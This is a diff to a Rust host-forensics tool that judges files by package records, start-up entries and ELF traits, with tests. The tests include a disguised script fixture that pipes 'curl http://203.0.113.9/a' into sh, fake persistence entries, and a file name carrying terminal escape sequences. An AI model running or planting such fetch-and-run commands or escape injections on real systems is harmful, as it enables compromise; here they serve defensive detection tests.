+    let (started_by, more) = starters(ctx, &names);
+    f.started_by = started_by;
+    f.notes.extend(more.into_iter().map(|h| Note { level: Level::Review, what: format!("{h} has more start-up files than are read here"), why: "one of those left out can name this file; that many are a way to hide one (T1564)".into() }));
     if temporary && let Some((by, _)) = f.started_by.first() {
         f.notes.push(Note { level: Level::Alert, what: format!("{by} starts it from a temporary directory"), why: "nothing that belongs to the system lives there, and anybody can write there (T1053, T1543)".into() });
     }
@@ -399,15 +658,22 @@ fn look_inside(f: &mut Facts, data: &[u8], packaged: bool, mode: u32) {
     let ext = f.path.rsplit('/').next().unwrap_or("").rsplit_once('.').map_or("", |(_, e)| e).to_ascii_lowercase();
     f.kind = kind.to_string();
     let program = kind.starts_with("ELF");
+    let cut = (data.len() as u64) < f.size;
+    if cut {
+        f.notes.push(Note { level: Level::Info, what: format!("only its first {} were looked into", fmt_bytes(data.len() as u64)), why: "the checksums are those of the whole file; what stands behind that part isn't judged here".into() });
+    }
     // a program that calls itself a picture or a text
     if (program || kind == "script" || kind.starts_with("Windows")) && matches!(ext.as_str(), "jpg" | "jpeg" | "png" | "gif" | "txt" | "log" | "pdf" | "doc" | "conf" | "css" | "ico" | "svg" | "mp3" | "mp4") {
         f.notes.push(Note { level: Level::Alert, what: format!("it is called .{ext}, but it is a {kind}"), why: "a program under a harmless name (T1036.008)".into() });
     }
-    if let Some(e) = elf::parse(data) {
+    if let Some(mut e) = elf::parse(data) {
+        e.cut = cut;
         f.kind = e.kind.clone();
         if e.made_with.contains(&"UPX") {
             f.notes.push(Note { level: if packaged { Level::Info } else { Level::Review }, what: "packed with UPX".into(), why: "it unpacks itself when it runs, so its content can't be read here; `upx -d` on a copy unpacks it (T1027.002)".into() });
-        } else if e.no_sections {
+        } else if e.overlapping {
+            f.notes.push(Note { level: Level::Review, what: "its section table lies: the sections together are longer than the file".into(), why: "no linker writes that: it was changed to mislead or to keep busy whoever examines it (T1027)".into() });
+        } else if e.no_sections && !cut {
             f.notes.push(Note { level: Level::Review, what: "it has no section table".into(), why: "every linker writes one: it was taken out, by a packer or against analysis (T1027.002)".into() });
         } else if e.sections.iter().any(|s| s.name == ".text" && s.size > 4096 && s.entropy > 7.4) {
             f.notes.push(Note { level: Level::Review, what: "its code looks compressed or encrypted".into(), why: "machine code has an entropy near 6 bits per byte, this has more than 7.4 (T1027.002)".into() });
@@ -417,10 +683,11 @@ fn look_inside(f: &mut Facts, data: &[u8], packaged: bool, mode: u32) {
                 f.notes.push(Note { level: Level::Review, what: format!("it looks for its libraries in {r} first"), why: "whoever can write there can put code into it (T1574.006)".into() });
             }
         }
-        if e.appended > 4096 && !packaged {
+        // (what UPX packed ends with its own data)
+        if e.appended > 4096 && !cut && !packaged && !e.made_with.contains(&"UPX") {
             f.notes.push(Note { level: Level::Review, what: format!("{} follow the end of the program", fmt_bytes(e.appended)), why: "installers and AppImages carry their files this way; so does hidden data (T1027.009)".into() });
         }
-        if e.interpreter.is_empty() && e.kind.contains("program") && !packaged && !e.made_with.contains(&"Go") {
+        if e.interpreter.is_empty() && e.kind.contains("program") && !packaged && !e.made_with.iter().any(|m| matches!(*m, "Go" | "UPX")) {
             f.notes.push(Note { level: Level::Info, what: "statically linked".into(), why: "it brings its libraries along and runs on any system; ordinary for Go, Rust and busybox, and usual for malware".into() });
         }
         f.elf = Some(e);
@@ -433,7 +700,8 @@ fn look_inside(f: &mut Facts, data: &[u8], packaged: bool, mode: u32) {
     if program || matches!(kind, "script" | "text" | "data") {
         f.inside = telling(data);
     }
-    if !packaged && program && mode & 0o6000 != 0 {
+    // (not where nobody could be asked)
+    if f.package.starts_with("none") && program && mode & 0o6000 != 0 {
         f.notes.push(Note { level: Level::Alert, what: "a setuid or setgid program that no package installed".into(), why: "whoever runs it gets its owner's rights: a common way to come back as root (T1548.001)".into() });
     }
 }
@@ -538,7 +806,7 @@ mod tests {
         };
         put("/tmp/.x.jpg", b"#!/bin/sh\ncurl http://203.0.113.9/a | sh\n");
         put("/etc/cron.d/job", b"# /tmp/.x.jpg\n* * * * * root /tmp/.x.jpg\n* * * * * root /tmp/.x.jpg2\n");
-        let ctx = Ctx::fake(root.clone(), Family::Debian, &[]);
+        let ctx = Ctx::fake(root.clone(), Family::Debian, &[("dpkg -S -- /tmp/.x.jpg", 1, "")]);
         let f = examine(&ctx, "/tmp/.x.jpg").unwrap();
         let _ = std::fs::remove_dir_all(&root.0);
         assert_eq!((f.kind.as_str(), f.size), ("script", 41));
@@ -548,5 +816,185 @@ mod tests {
         assert!(why.contains("T1036.008") && why.contains("T1564.001") && why.contains("downloads something"), "{why}");
         assert!(f.notes.is_sorted_by_key(|n| n.level) && f.package.starts_with("none"));
         assert!(examine(&ctx, "x").is_err() && examine(&ctx, "/nothing").is_err());
+    }
+
+    /// An empty tree of this name, with /bin and the like as links to /usr, and what puts files into it.
+    fn tree(name: &str) -> (Root, impl Fn(&str, &[u8])) {
+        let root = Root(std::env::temp_dir().join(format!("ctrlpanel-examine-{name}-{}", std::process::id())));
+        let _ = std::fs::remove_dir_all(&root.0);
+        for d in ["bin", "sbin", "lib"] {
+            std::fs::create_dir_all(root.p(&format!("/usr/{d}"))).unwrap();
+            std::os::unix::fs::symlink(format!("usr/{d}"), root.p(&format!("/{d}"))).unwrap();
+        }
+        let r = root.clone();
+        let put = move |p: &str, b: &[u8]| {
+            std::fs::create_dir_all(r.p(p).parent().unwrap()).unwrap();
+            std::fs::write(r.p(p), b).unwrap();
+        };
+        (root, put)
+    }
+
+    /// The package, the worst level and the notes of a file, asked with these commands.
+    fn asked(root: &Root, family: Family, path: &str, cmds: &[(&str, i32, &str)]) -> (String, Option<Level>, String) {
+        let f = examine(&Ctx::fake(root.clone(), family, cmds), path).unwrap();
+        (f.package.clone(), f.notes.first().map(|n| n.level), f.notes.iter().map(|n| format!("{}: {}\n", n.what, n.why)).collect())
+    }
+
+    /// Its package is found by any of its names, whichever the database has, and its content is compared
+    /// with what is on record there.
+    #[test]
+    fn a_file_by_each_of_its_names() {
+        let (root, put) = tree("names");
+        put("/usr/bin/su", b"test");
+        std::fs::set_permissions(root.p("/usr/bin/su"), std::os::unix::fs::PermissionsExt::from_mode(0o4755)).unwrap();
+        // 098f6bcd4621d373cade4e832627b4f6 is md5("test")
+        put("/var/lib/dpkg/info/util-linux.md5sums", b"098f6bcd4621d373cade4e832627b4f6  usr/bin/su\n");
+        for path in ["/bin/su", "/usr/bin/su"] {
+            let other = if path == "/bin/su" { "/usr/bin/su" } else { "/bin/su" };
+            let ask = format!("dpkg -S -- {path} {other}");
+            // Ubuntu 24.04 lists it under /usr, Debian 12 without
+            for listed in ["util-linux: /usr/bin/su\n", "util-linux: /bin/su\n"] {
+                let (pkg, worst, why) = asked(&root, Family::Debian, path, &[(&ask, 1, listed)]);
+                assert_eq!((pkg.as_str(), worst.filter(|l| *l == Level::Alert)), ("util-linux; its content is as installed", None), "{path}: {why}");
+            }
+        }
+        put("/var/lib/dpkg/info/util-linux.md5sums", b"d41d8cd98f00b204e9800998ecf8427e  usr/bin/su\n");
+        let (pkg, worst, why) = asked(&root, Family::Debian, "/bin/su", &[("dpkg -S -- /bin/su /usr/bin/su", 1, "util-linux: /usr/bin/su\n")]);
+        assert!(pkg.contains("differs") && worst == Some(Level::Alert) && why.contains("T1554"), "{pkg} {why}");
+        // rpm finds /bin/su and prints /usr/bin/su; pacman's list is an mtree
+        let rpm = "rpm -qf --qf [%{=NAME}\t%{FILENAMES}\t%{FILEDIGESTS}\t%{FILEFLAGS}\t%{FILEVERIFYFLAGS}\n] -- /bin/su";
+        let sum = |c: char| format!("util-linux\t/usr/bin/mount\t{0}\t0\t4294967295\nutil-linux\t/usr/bin/su\t{1}\t0\t4294967295\n", "0".repeat(64), if c == 't' { "9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08".to_string() } else { "1".repeat(64) });
+        let verify = "rpm -Vf --nofiledigest --nodeps --noscripts -- /bin/su";
+        assert_eq!(asked(&root, Family::Rhel, "/bin/su", &[(rpm, 0, &sum('t'))]).0, "util-linux; its content is as installed");
+        let (pkg, worst, _) = asked(&root, Family::Rhel, "/bin/su", &[(rpm, 0, &sum('x')), (verify, 1, "SM.....T.    /usr/bin/su\n")]);
+        assert_eq!((pkg.as_str(), worst), ("util-linux; its content differs from the package's; not as the package has it: mode", Some(Level::Alert)));
+        assert_eq!(asked(&root, Family::Rhel, "/bin/su", &[(rpm, 0, &sum('t')), (verify, 1, ".......T.    /usr/bin/su\n")]).0, "util-linux; its content is as installed; not as the package has it: modification time");
+        assert!(asked(&root, Family::Rhel, "/bin/su", &[(rpm, 1, "file /bin/su is not owned by any package\n")]).0.starts_with("none"));
+        let list = |sum: &str| format!("#mtree\n/set type=file\n./usr/bin/\\133 sha256digest=x\n./usr/bin/su time=1.0 mode=4755 size=4 sha256digest={sum}\n");
+        let pacman = |list: &str| asked(&root, Family::Arch, "/bin/su", &[("pacman -Qqo -- /bin/su", 0, "util-linux\n"), ("pacman -Q -- util-linux", 0, "util-linux 2.41-1\n"), ("gzip -dc -- /var/lib/pacman/local/util-linux-2.41-1/mtree", 0, list)]);
+        assert_eq!(pacman(&list("9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08")).0, "util-linux; its content is as installed");
+        assert_eq!(pacman(&list(&"0".repeat(64))).1, Some(Level::Alert));
+        // who can't be asked says nothing about the file
+        let (pkg, _, why) = asked(&root, Family::Debian, "/bin/su", &[]);
+        assert!(pkg.starts_with("unknown: dpkg can't be asked") && !why.contains("no package installed"), "{pkg} {why}");
+        let _ = std::fs::remove_dir_all(&root.0);
+    }
+
+    /// A configuration file is there to be changed; a path with a pattern's characters is a path; and a file
+    /// without a recorded checksum isn't said to be as installed.
+    #[test]
+    fn what_else_the_database_says() {
+        let (root, put) = tree("records");
+        put("/etc/bash.bashrc", b"mine");
+        put("/usr/bin/[", b"test");
+        put("/usr/bin/x", b"test");
+        put("/var/lib/dpkg/info/coreutils.md5sums", b"098f6bcd4621d373cade4e832627b4f6  usr/bin/[\n");
+        let conf = "dpkg-query -W -f=${Conffiles}\n -- bash";
+        let (pkg, worst, _) = asked(&root, Family::Debian, "/etc/bash.bashrc", &[("dpkg -S -- /etc/bash.bashrc", 0, "bash: /etc/bash.bashrc\n"), (conf, 0, "\n /etc/bash.bashrc 3aa8b92d1dd6ddf4daaedc019662f1dc\n /etc/skel/.bashrc 1f98b8f3f3c8f8927eca945d59dcc1c6 obsolete\n")]);
+        assert!(pkg == "bash; a configuration file, changed since" && worst != Some(Level::Alert), "{pkg}");
+        assert_eq!(asked(&root, Family::Debian, "/usr/bin/[", &[("dpkg -S -- /usr/bin/\\[ /bin/\\[", 0, "coreutils: /usr/bin/[\n")]).0, "coreutils; its content is as installed");
+        assert!(asked(&root, Family::Debian, "/usr/bin/x", &[("dpkg -S -- /usr/bin/x /bin/x", 0, "x: /usr/bin/x\n")]).0.contains("nothing on record"));
+        // a link's mode reads 0777 and says nothing, and it has no content to compare
+        std::os::unix::fs::symlink("x", root.p("/usr/bin/l")).unwrap();
+        let (pkg, _, why) = asked(&root, Family::Debian, "/usr/bin/l", &[("dpkg -S -- /usr/bin/l /bin/l", 0, "x: /usr/bin/l\n")]);
+        assert!(pkg == "x" && !why.contains("can write"), "{pkg} {why}");
+        assert_eq!(asked(&root, Family::Debian, "/usr/bin", &[("dpkg -S -- /usr/bin", 0, "bash, coreutils, dash: /usr/bin\n")]).0, "bash and 2 more");
+        let _ = std::fs::remove_dir_all(&root.0);
+    }
+
+    /// A diverted name isn't its package's file any more: that one has the other name.
+    #[test]
+    fn diverted_files() {
+        let (root, put) = tree("diverted");
+        put("/usr/bin/users", b"#!/bin/sh\n");
+        put("/usr/bin/users.distrib", b"test");
+        put("/var/lib/dpkg/info/coreutils.md5sums", b"098f6bcd4621d373cade4e832627b4f6  usr/bin/users\n");
+        let local = "local diversion from: /usr/bin/users\nlocal diversion to: /usr/bin/users.distrib\n";
+        let owned = format!("{local}coreutils: /usr/bin/users\n");
+        let (here, aside) = ("dpkg -S -- /usr/bin/users /bin/users", "dpkg -S -- /usr/bin/users.distrib /bin/users.distrib");
+        let (pkg, worst, why) = asked(&root, Family::Debian, "/usr/bin/users", &[(here, 1, &owned)]);
+        assert!(pkg.starts_with("none") && worst == Some(Level::Review) && why.contains("the file of coreutils, which is now /usr/bin/users.distrib (a local diversion)") && why.contains("T1554"), "{pkg} {why}");
+        let (pkg, _, why) = asked(&root, Family::Debian, "/usr/bin/users.distrib", &[(aside, 1, local), (here, 1, &owned)]);
+        assert!(pkg == "coreutils; its content is as installed" && why.contains("moved here by a local diversion"), "{pkg} {why}");
+        // noted without moving the file: the package's own is still in its place
+        put("/usr/bin/users", b"test");
+        assert_eq!(asked(&root, Family::Debian, "/usr/bin/users", &[(here, 1, &owned)]).0, "coreutils; its content is as installed");
+        // a package's diversion counts for the package that made it, if it lists the file
+        put("/var/lib/dpkg/info/postgresql-common.md5sums", b"098f6bcd4621d373cade4e832627b4f6  usr/bin/users\n");
+        let theirs = "diversion by postgresql-common from: /usr/bin/users\ndiversion by postgresql-common to: /usr/bin/users.distrib\n";
+        let (pkg, worst, why) = asked(&root, Family::Debian, "/usr/bin/users", &[(here, 1, &format!("{theirs}libpq-dev, postgresql-common: /usr/bin/users\n"))]);
+        assert!(pkg == "postgresql-common; its content is as installed" && worst != Some(Level::Alert) && why.contains("the file of libpq-dev"), "{pkg} {why}");
+        put("/usr/bin/users", b"mine");
+        let (pkg, _, why) = asked(&root, Family::Debian, "/usr/bin/users", &[(here, 1, &format!("{theirs}coreutils: /usr/bin/users\n"))]);
+        assert!(pkg.starts_with("none") && why.contains("a diversion of the package postgresql-common"), "{pkg} {why}");
+        // the placeholders of a merged /usr divert names nobody has any more
+        let (pkg, _, why) = asked(&root, Family::Debian, "/usr/bin/users.distrib", &[(aside, 1, "diversion by coreutils from: /bin/users.distrib\ndiversion by coreutils to: /bin/users.distrib.usr-is-merged\ncoreutils: /usr/bin/users.distrib\n")]);
+        assert!(pkg.starts_with("coreutils") && !why.contains("diversion"), "{pkg} {why}");
+        let _ = std::fs::remove_dir_all(&root.0);
+    }
+
+    /// Start-up files are found whatever they are called, their names are shown without what a terminal
+    /// would act on, a job may name the file another way, and reading leaves no trace on any of them.
+    #[test]
+    fn what_starts_it_is_read_quietly() {
+        let (root, put) = tree("starters");
+        put("/tmp/implant", b"test");
+        put("/usr/bin/helper", b"test");
+        put("/etc/cron.d/job", b"* * * * * root /bin/helper --password=FAKEPW\n");
+        let auto = root.p("/root/.config/autostart");
+        std::fs::create_dir_all(&auto).unwrap();
+        let odd = |n: &[u8]| auto.join(std::ffi::OsStr::from_bytes(n));
+        for n in [&b"a\x1b]0;OWNED\x07\x1b[2Jb.desktop"[..], b"b\xff.desktop"] {
+            std::fs::write(odd(n), b"[Desktop Entry]\nExec=/tmp/implant\n").unwrap();
+        }
+        let home = root.p("/home").join(std::ffi::OsStr::from_bytes(b"j\xf6rg"));
+        std::fs::create_dir_all(&home).unwrap();
+        std::fs::write(home.join(".bashrc"), b"/tmp/implant &\n").unwrap();
+        // read long ago: an ordinary read would note the time now
+        let old = std::time::UNIX_EPOCH + std::time::Duration::from_secs(1_000_000_000);
+        let read = [root.p("/tmp/implant"), root.p("/etc/cron.d/job"), odd(b"b\xff.desktop")];
+        for p in &read {
+            std::fs::File::options().write(true).open(p).unwrap().set_times(std::fs::FileTimes::new().set_accessed(old)).unwrap();
+        }
+        let ctx = Ctx::fake(root.clone(), Family::Other, &[]);
+        let f = examine(&ctx, "/tmp/implant").unwrap();
+        let at: Vec<&str> = f.started_by.iter().map(|(p, _)| p.as_str()).collect();
+        assert_eq!(at, ["/home/j\\xf6rg/.bashrc:1", "/root/.config/autostart/a\u{fffd}]0;OWNED\u{fffd}\u{fffd}[2Jb.desktop:2", "/root/.config/autostart/b\\xff.desktop:2"]);
+        let all = serde_json::to_value(&f).unwrap().to_string();
+        assert!(!all.contains("\\u001b") && !all.contains("\\u0007") && f.notes.iter().any(|n| n.level == Level::Alert && n.what.contains("j\\xf6rg/.bashrc:1 starts it")));
+        for p in &read {
+            assert_eq!(std::fs::metadata(p).unwrap().accessed().unwrap(), old, "{} was read", p.display());
+        }
+        // (its password isn't shown)
+        assert_eq!(examine(&ctx, "/usr/bin/helper").unwrap().started_by, [("/etc/cron.d/job:1".to_string(), "* * * * * root /bin/helper --password=(left out)".to_string())]);
+        let _ = std::fs::remove_dir_all(&root.0);
+    }
+
+    /// Of a program longer than what is looked into, nothing is said about the end that wasn't read.
+    #[test]
+    fn the_start_of_a_long_program() {
+        let (root, put) = tree("long");
+        let mut b = vec![0u8; 4096];
+        b[..6].copy_from_slice(b"\x7fELF\x02\x01");
+        // a section table of 30 entries, past the part that is looked into
+        for (at, v) in [(16, 2u16), (18, 62), (58, 64), (60, 30)] {
+            b[at..at + 2].copy_from_slice(&v.to_le_bytes());
+        }
+        b[40..48].copy_from_slice(&(INSIDE_MAX as u64 + 4096).to_le_bytes());
+        put("/opt/long", &b);
+        std::fs::File::options().write(true).open(root.p("/opt/long")).unwrap().set_len(INSIDE_MAX as u64 + (64 << 10)).unwrap();
+        let f = examine(&Ctx::fake(root.clone(), Family::Other, &[]), "/opt/long").unwrap();
+        let _ = std::fs::remove_dir_all(&root.0);
+        let what: Vec<&str> = f.notes.iter().map(|n| n.what.as_str()).collect();
+        assert!(f.elf.unwrap().cut && what.contains(&"only its first 64.0 MiB were looked into") && !what.iter().any(|w| w.contains("section table") || w.contains("follow the end")), "{what:?}");
+    }
+
+    /// An error names the path as it was given, but not what a terminal would act on.
+    #[test]
+    fn errors_are_plain_text() {
+        let (root, _) = tree("errors");
+        let e = examine(&Ctx::fake(root.clone(), Family::Other, &[]), "/tmp/\x1b[2J\u{9b}x").unwrap_err();
+        let _ = std::fs::remove_dir_all(&root.0);
+        assert!(!e.chars().any(char::is_control) && e.contains("[2J"), "{e:?}");
     }
 }
